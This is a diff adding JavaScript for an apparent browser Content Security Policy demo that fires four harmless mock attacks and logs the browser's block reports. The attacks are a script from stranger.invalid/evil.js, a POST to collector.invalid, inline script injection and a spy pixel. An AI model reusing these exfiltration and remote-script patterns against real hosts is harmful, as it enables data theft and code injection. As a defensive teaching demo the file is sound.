@@ -1,0 +1,85 @@
+// Real, harmless attempts to break the rules in _headers. The browser blocks them and reports back.
+// The .invalid addresses can never belong to a real server.
+import { launch } from './scene.js';
+
+const attacks = {
+  stranger: {
+    name: "Load a stranger's script",
+    why: 'Scripts may only come from sources I approved.',
+    throwIt: () => launch('crate', 0),
+    attempt() {
+      const script = document.createElement('script');
+      script.src = 'https://stranger.invalid/evil.js';
+      document.head.append(script);
+      script.remove();
+    },
+  },
+  send: {
+    name: 'Send data to a stranger',
+    why: 'The page may not talk to servers I did not approve.',
+    throwIt: () => launch('bottle', 1, true),
+    attempt() {
+      fetch('https://collector.invalid/', { method: 'POST', body: 'hello' }).catch(() => {});
+    },
+  },
+  inject: {
+    name: 'Inject some code',
+    why: 'Code written straight into the page never runs.',
+    throwIt: () => launch('coconut', 1),
+    attempt() {
+      const script = document.createElement('script');
+      script.textContent = 'window.escaped = true';
+      document.head.append(script);
+      script.remove();
+    },
+  },
+  pixel: {
+    name: 'Plant a spy pixel',
+    why: 'Images may only come from this site.',
+    throwIt: () => launch('gull', 0),
+    attempt() {
+      new Image().src = 'https://spy.invalid/pixel.gif';
+    },
+  },
+};
+
+const log = document.getElementById('log');
+const waiting = new Map();
+
+function report(id, result) {
+  document.getElementById('empty')?.remove();
+  const row = document.createElement('li');
+  for (const [tag, text] of [['b', attacks[id].name], ['span', attacks[id].why], ['code', result]]) {
+    const part = document.createElement(tag);
+    part.textContent = text;
+    row.append(part);
+  }
+  log.prepend(row);
+  while (log.children.length > 6) log.lastElementChild.remove();
+}
+
+function attackBehind({ effectiveDirective, blockedURI }) {
+  if (effectiveDirective === 'connect-src') return 'send';
+  if (effectiveDirective === 'img-src') return 'pixel';
+  if (effectiveDirective.startsWith('script-src')) return blockedURI === 'inline' ? 'inject' : 'stranger';
+}
+
+document.addEventListener('securitypolicyviolation', event => {
+  const id = attackBehind(event);
+  if (!waiting.has(id)) return;
+  clearTimeout(waiting.get(id));
+  waiting.delete(id);
+  report(id, `Blocked by ${event.effectiveDirective}: ${event.blockedURI}`);
+});
+
+for (const [id, attack] of Object.entries(attacks)) {
+  document.getElementById(id).addEventListener('click', () => {
+    if (waiting.has(id)) return;
+    attack.throwIt();
+    waiting.set(id, setTimeout(() => {
+      waiting.delete(id);
+      report(id, id === 'inject' && window.escaped ? 'It got through!' : 'The browser reported no block');
+    }, 1500));
+    attack.attempt();
+  });
+}
